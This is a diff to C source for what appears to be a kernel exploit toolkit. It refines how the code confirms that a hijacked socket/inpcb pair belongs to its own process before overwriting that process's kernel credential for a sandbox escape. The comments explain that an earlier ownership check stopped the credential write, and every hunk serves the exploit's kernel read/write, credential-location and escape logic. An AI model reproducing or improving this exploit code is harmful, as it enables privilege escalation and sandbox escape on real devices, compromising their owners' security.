@@ -535,6 +535,7 @@ static int g_label_embedded = 0;
 // write was planned from an assumed layout instead of a measured one.
 static int g_label_proven = 0;
 static int g_socket_is_self = 0;
+static int g_krw_socket_published = 0;
 static size_t g_cred_obj_span = UCRED_SIZE;  // discovered credential element
 static int g_label_slot_used = -1;
 static uint64_t g_self_proc = 0;
@@ -601,6 +602,13 @@ void sword_support_set_krw_socket(uint64_t socket_kaddr)
 
 void sword_support_set_krw_socket_pair(uint64_t socket_kaddr, uint64_t pcb_kaddr)
 {
+    // The exploit only ever publishes the socket whose inpcb holds the icmp6
+    // filter pointer it planted itself, so a published pair is by construction a
+    // socket belonging to this process. Recorded because so_last_pid cannot carry
+    // that proof (see the ownership block in locate_self_credential).
+    if (socket_kaddr && pcb_kaddr) {
+        g_krw_socket_published = 1;
+    }
     if (g_krw_socket_kaddr != socket_kaddr || g_krw_pcb_kaddr != pcb_kaddr) {
         g_krw_socket_kaddr = socket_kaddr;
         g_krw_pcb_kaddr = pcb_kaddr;
@@ -1399,20 +1407,40 @@ static int locate_self_credential(uint64_t *ucred_out, uint64_t *label_out,
     g_self_ucred = found_ucred;
     g_self_label = found_label;
 
-    // uid and gid match is not proof of ownership: every user app on the device
-    // runs with the same uid/gid, and the KRW socket is chosen from the inpcb
-    // list rather than from this process's own fd table, so its so_cred can
-    // legitimately belong to another process. so_last_pid is the field that says
-    // whose syscall last used this socket, and the validated proc chain is the
-    // other proof; without one of them a credential write is a write into someone
-    // else's task.
+    // uid/gid equality proves nothing on its own (every user app runs as 501), so
+    // ownership has to come from somewhere else. Three sources, in order of how
+    // much they cost:
+    //
+    //   published pair   the exploit hands over the socket only after locating the
+    //                    inpcb whose icmp6filt it overwrote through its own control
+    //                    socket, and the pcb's so pointer reads back as that socket.
+    //                    That is a mutual link inside objects we created: this is our
+    //                    socket, so its so_cred is our credential.
+    //   proc chain       only with live probing enabled.
+    //   so_last_pid      kept as a cross-check, not as a gate. The table puts it at
+    //                    so_cred+4, which is the high half of the credential pointer
+    //                    on this release, so the value read there is 0xffffffxx and
+    //                    cannot match a pid. Treating that mismatch as "not ours" was
+    //                    the bug that made tableonly-6 write nothing at all.
     uint32_t sock_pid = 0;
     sword_read32_obj(g_krw_socket_kaddr + g_offsets.socket_last_pid, &sock_pid,
                      g_krw_socket_kaddr, SOCKET_SCAN_SPAN);
-    g_socket_is_self = (sock_pid == (uint32_t)getpid());
+    uint64_t pcb_back = 0;
+    if (g_krw_socket_published && g_krw_pcb_kaddr) {
+        sword_read64_obj(g_krw_pcb_kaddr + g_offsets.inpcb_socket, &pcb_back,
+                         g_krw_pcb_kaddr, 0x280);
+        pcb_back = UNSIGN_PTR(pcb_back);
+    }
+    int pair_linked = (pcb_back == g_krw_socket_kaddr);
+    g_socket_is_self = (sock_pid == (uint32_t)getpid()) || pair_linked;
     report_append(report, report_size,
-                  "socket+%#llx so_last_pid = %u, this process = %u, proc chain "
-                  "validated = %s -> credential is %s.\n",
+                  "ownership: exploit published this socket/pcb pair = %s, pcb->so = "
+                  "%#llx (socket %#llx) -> %s; word at socket+%#llx = %u vs pid %u "
+                  "(informational); proc chain = %s -> credential is %s.\n",
+                  g_krw_socket_published ? "yes" : "no",
+                  (unsigned long long)pcb_back,
+                  (unsigned long long)g_krw_socket_kaddr,
+                  pair_linked ? "linked" : "not linked",
                   (unsigned long long)g_offsets.socket_last_pid,
                   (unsigned)sock_pid, (unsigned)getpid(),
                   g_runtime.proc_found ? "yes" : "no",
@@ -1500,7 +1528,7 @@ static int have_current_cs_platform_binary(void)
 // Bumped whenever the escape logic changes, and printed at the top of every
 // post-KRW report and into the on-disk escape log. A panic log alone cannot say
 // which build produced it; this string can.
-#define SWORDLAB_ESCAPE_BUILD "tableconfirm-7"
+#define SWORDLAB_ESCAPE_BUILD "ownerevidence-8"
 
 // Which revision of the escape logic this binary contains. Printed at the head of
 // every report and shown by the app as soon as a module is loaded, because a
